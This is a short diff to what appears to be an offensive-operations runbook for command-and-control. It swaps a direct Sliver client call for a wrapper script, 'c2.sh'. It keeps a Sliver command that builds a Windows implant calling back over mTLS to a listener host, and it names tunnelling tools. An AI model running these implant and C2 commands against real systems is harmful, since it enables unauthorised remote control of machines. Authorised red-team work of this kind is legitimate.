@@ -186,9 +186,10 @@ AdaptixC2 (maintained, modular — use when Sliver defaults get burned), dnscat2
 egress), chisel/ligolo/frp/rathole/gost (tunnels).
 
 ```
-## sliver headless
+## sliver — full chain is scripts/c2.sh (see docs/c2.md)
+## manual generate: target is https://<tunnel>:443, listener is `http` (edge terminates TLS)
 timeout: 300
-cmd: sliver-client --rc art/$HOST/rc/generate.rc
+cmd: scripts/c2.sh up $HOST --os linux --proto http
 # generate.rc: generate --mtls $LH:8888 --os windows --arch amd64 --save art/$HOST/implant.exe
 parse: sessions -j | jq -r '.[]|"\(.ID) \(.RemoteAddress) \(.Hostname)"'
 ```
